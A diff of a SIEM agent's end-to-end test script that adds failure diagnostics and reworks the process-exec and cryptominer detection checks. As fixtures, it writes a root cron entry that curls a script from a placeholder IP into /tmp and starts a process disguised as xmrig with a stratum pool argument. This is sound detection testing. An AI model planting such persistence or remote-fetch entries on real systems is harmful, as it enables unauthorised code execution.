@@ -98,6 +98,16 @@ async function diagnose(what: string) {
   } catch (e: any) { note(`event count failed: ${e.message}`); }
   note(`auditctl -s: ${sh("auditctl -s 2>&1 | tr '\\n' ' '").out.slice(0, 200) || "(no output)"}; audit.log ${existsSync("/var/log/audit/audit.log") ? "exists" : "absent"}; ufw: ${sh("ufw status 2>&1 | head -1").out || "(none)"}`);
   if (hadSystemd) note(`agent journal: ${sh("journalctl -u exsiem-agent -n 60 --no-pager -o cat 2>&1").out.replace(/\s+/g, " ").slice(-2500)}`);
+  try {
+    for (const src of ["process-exec", "cryptominer"]) {
+      const r = await db.query(`SELECT to_char(timestamp, 'HH24:MI:SS') AS t, left(message, 160) AS m FROM security_logs WHERE tenant_id = $1 AND source_agent_id = $2 AND source = $3 AND timestamp >= $4 ORDER BY timestamp DESC LIMIT 8`, [tenantId, agentId, src, new Date(STARTED - 60_000)]);
+      note(`${src} events (newest first): ${r.rows.map((x: any) => `${x.t} ${x.m}`).join(" | ") || "none"}`);
+    }
+  } catch (e: any) { note(`event read failed: ${e.message}`); }
+  note(`journal, those modules: ${sh("journalctl -u exsiem-agent --no-pager -o cat 2>&1 | grep -a -i -E 'process-exec|cryptominer|proctree|sync failed|baseline' | tail -15").out.replace(/\s+/g, " ").slice(0, 2500) || "(nothing)"}`);
+  note(`the lane's processes now: ${sh("ps -eo pid,ppid,etimes,args | grep -E 'exsp|xmrig' | grep -v grep").out.replace(/\s+/g, " ").slice(0, 400) || "(none running)"}`);
+  const g = await api(`/api/agents/${agentId}`).catch(() => null);
+  note(`agent record: status ${g?.json?.status}, capabilities ${JSON.stringify(g?.json?.capabilities ?? g?.json?.cloudMetadata?.capabilities ?? null)?.slice(0, 300)}`);
 }
 const okd = async (c: unknown, m: string) => { ok(c, m); if (!c) await diagnose(m); };
 const alertWith = (re: RegExp, ms: number) => waitFor(async () => (await db.query(
@@ -202,11 +212,15 @@ try {
 
   // ── 3. process telemetry ──────────────────────────────────────────────────
   console.log("\n3. a process started here is reported with its command line");
-  // sleep adds its arguments up, so "300 0.<digits>" is a unique argument it
-  // accepts (one it rejects exits at once, before its command line is read).
+  // A renamed copy of node, which runs whatever it is called. Not of
+  // /bin/sleep: on Ubuntu 26.04 that is the uutils multicall binary, which
+  // picks the tool by its own name, so a renamed copy exits at once — before
+  // any monitor sees it — and the agent was blamed for missing it.
   const victim = join(work, `exsp${RUN}`);
   const marker = `0.${String(STARTED).slice(-6)}`;
-  sh(`cp /bin/sleep '${victim}' && ('${victim}' 300 ${marker} >/dev/null 2>&1 &)`);
+  const idle = `-e 'setTimeout(() => {}, 300000)'`;
+  sh(`cp '${process.execPath}' '${victim}' && ('${victim}' ${idle} 300 ${marker} >/dev/null 2>&1 &)`);
+  ok(!!sh(`pgrep -f 'exsp${RUN}'`).out, `the process is running (${sh(`pgrep -f 'exsp${RUN}'`).out || "it is not"})`);
   const pe = await eventWith("process-exec", `exsp${RUN}`, new RegExp(`exsp${RUN}`), 60000);
   await okd(!!pe && pe.message.includes(`300 ${marker}`), `exec reported with its arguments: ${pe?.message.slice(0, 160) ?? "(none)"}`);
 
@@ -215,7 +229,7 @@ try {
   writeFileSync(CRON, `*/5 * * * * root /usr/bin/curl -fsS http://203.0.113.5/u.sh -o /tmp/u.sh\n`);
   mkdirSync("/etc/systemd/system", { recursive: true });
   writeFileSync(UNIT, `[Unit]\nDescription=lane\n[Service]\nExecStart=/tmp/exsiem-lane-${RUN}-svc\n[Install]\nWantedBy=multi-user.target\n`);
-  const pc = await eventWith("persistence", `exsiem-lane-${RUN}`, new RegExp(`exsiem-lane-${RUN}(?!\\.service)`), 120000);
+  const pc = await eventWith("persistence", `cron exsiem-lane-${RUN}`, new RegExp(`\\bcron exsiem-lane-${RUN}\\b`), 120000);
   await okd(!!pc && /T1053\.003/.test(pc.message), `the cron entry is reported as T1053.003: ${pc?.message.slice(0, 170) ?? "(none)"}`);
   const pu = await eventWith("persistence", `exsiem-lane-${RUN}.service`, new RegExp(`exsiem-lane-${RUN}\\.service`), 60000);
   await okd(!!pu && /T1543\.002/.test(pu.message), `the systemd unit is reported as T1543.002: ${pu?.message.slice(0, 170) ?? "(none)"}`);
@@ -238,7 +252,8 @@ try {
 
   // ── 7. cryptominer ────────────────────────────────────────────────────────
   console.log("\n7. a process carrying a miner's name and pool is reported");
-  sh(`cp /bin/sleep '${MINER}' && (exec -a "${MINER} --donate-level 1 -o stratum+tcp://pool.example:3333" '${MINER}' 300 >/dev/null 2>&1 &)`);
+  sh(`cp '${process.execPath}' '${MINER}' && (exec -a "${MINER} --donate-level 1 -o stratum+tcp://pool.example:3333" '${MINER}' ${idle} >/dev/null 2>&1 &)`);
+  ok(!!sh(`pgrep -f 'xmrig-${RUN}'`).out, "the miner-named process is running");
   const cm = await eventWith("cryptominer", `xmrig-${RUN}`, /xmrig/, 120000);
   await okd(!!cm && /T1496/.test(cm.message), `reported as T1496: ${cm?.message.slice(0, 170) ?? "(none)"}`);
 
